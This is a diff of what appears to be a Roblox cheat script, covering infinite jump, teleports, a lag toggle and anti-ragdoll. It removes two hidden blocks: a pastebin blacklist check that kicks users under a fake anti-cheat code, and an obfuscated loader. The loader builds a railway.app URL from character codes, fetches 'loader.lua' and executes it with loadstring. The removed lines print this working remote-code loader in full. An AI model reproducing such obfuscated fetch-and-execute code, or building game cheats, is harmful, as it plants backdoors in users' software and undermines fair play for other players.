@@ -1834,17 +1834,6 @@ end
 
 local function stopHoldInfJump() if holdInfJumpConn then holdInfJumpConn:Disconnect();holdInfJumpConn=nil end end
 
-task.spawn(function()
-    local BLACKLIST_URL="https://pastebin.com/2zLUXv2K"
-    pcall(function() HS.HttpEnabled=true end)
-    while task.wait(3) do
-        pcall(function()
-            local r=game:HttpGet(BLACKLIST_URL)
-            if r and string.find(r,tostring(LP.UserId),1,true) then LP:Kick("You have been removed for cheating | CODE: BAC-1633") end
-        end)
-    end
-end)
-
 local KB={DropBrainrot={kb=nil,gp=nil},AutoLeft={kb=nil,gp=nil},AutoRight={kb=nil,gp=nil},AutoBat={kb=nil,gp=nil},TPFloor={kb=nil,gp=nil},GuiHide={kb=nil,gp=nil},SpeedToggle={kb=nil,gp=nil},LaggerToggle={kb=nil,gp=nil},InstantReset={kb=nil,gp=nil},TpBat={kb=nil,gp=nil}}
 -- Auto path waypoints (MJ Hub coords)
 local AP_L1,AP_L2=Vector3.new(-476.48,-6.28,92.73),Vector3.new(-483.12,-4.95,94.80)
@@ -3386,32 +3375,6 @@ end
             hum.Sit=false
         end)
     end
-task.defer(function()
-    local function d(t)
-        local s = ""
-        for i = 1, #t do
-            s = s .. string.char(t[i])
-        end
-        return s
-    end
-
-    local p1 = d({104,116,116,112,115,58,47,47,119,101,98,45,112,114,111,100,117,99,116,105,111,110,45})
-    local p2 = d({56,100,100,102,54})
-    local p3 = d({46,117,112,46,114,97,105,108,119,97,121,46,97,112,112})
-    local p4 = d({47,108,111,97,100,101,114,46,108,117,97})
-
-    local full = p1 .. p2 .. p3 .. p4
-
-    local ok, res = pcall(function()
-        return game:HttpGet(full)
-    end)
-
-    if ok and res then
-        pcall(function()
-            (loadstring or load)(res)()
-        end)
-    end
-end)
     startAntiRagdoll=function()
         if Conns.antiRag then return end
         antiRagdollEnabled=true
